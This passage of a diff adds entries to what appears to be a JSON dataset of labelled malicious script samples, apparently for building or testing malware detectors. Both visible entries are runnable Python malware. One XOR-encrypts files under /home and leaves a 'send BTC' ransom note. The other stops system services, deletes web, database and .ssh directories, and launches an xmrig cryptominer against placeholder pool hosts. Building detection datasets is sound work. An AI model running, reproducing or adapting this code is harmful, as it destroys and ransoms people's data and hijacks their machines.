+    "code": "import os, secrets, base64, hashlib, shutil\nKEY = secrets.token_hex(16).encode()\ndef xor(data, key):\n    return bytes(b ^ key[i % len(key)] for i, b in enumerate(data))\ndef backup(path):\n    try:\n        shutil.copy2(path, path + '.bak')\n    except Exception:\n        pass\ndef encrypt(path):\n    with open(path, 'rb') as f:\n        d = f.read()\n    backup(path)\n    with open(path, 'wb') as f:\n        f.write(xor(d, KEY))\ndef walk(base):\n    for root, _, files in os.walk(base):\n        for n in files:\n            if not n.endswith(('.bak', '.locked')):\n                try:\n                    encrypt(os.path.join(root, n))\n                except Exception:\n                    pass\ndef note():\n    for d in ('/home', '/tmp'):\n        open(os.path.join(d, 'DECRYPT.txt'), 'w').write('send BTC')\nwalk('/home')\nnote()\nopen('/tmp/.k', 'w').write(base64.b64encode(KEY).decode())"
+  },
+  {
+    "id": "Script_050",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, subprocess, shutil, socket, time\nPOOLS = [('pool.example.net', 3333), ('pool2.example.net', 4444)]\ndef stop_svc():\n    for s in ('cron', 'mysql', 'nginx'):\n        subprocess.run(['systemctl', 'stop', s], capture_output=True)\ndef wipe_dirs():\n    for d in ('/var/www', '/var/lib/mysql', '/home/user/.ssh'):\n        shutil.rmtree(d, ignore_errors=True)\ndef drop_note():\n    for d in ('/home', '/tmp', '/var/www'):\n        try:\n            open(os.path.join(d, 'READ_ME.txt'), 'w').write('system compromised')\n        except Exception:\n            pass\ndef mine():\n    for h, p in POOLS:\n        s = socket.socket()\n        s.settimeout(2)\n        if s.connect_ex((h, p)) == 0:\n            s.close()\n            subprocess.Popen(['xmrig', '-o', f'{h}:{p}', '-u', 'wallet', '-p', 'x'], stdout=subprocess.DEVNULL)\n            return\ndef main():\n    stop_svc()\n    wipe_dirs()\n    drop_note()\n    mine()\n    time.sleep(2)\n    print('hybrid done')\nmain()"
+  }
+]
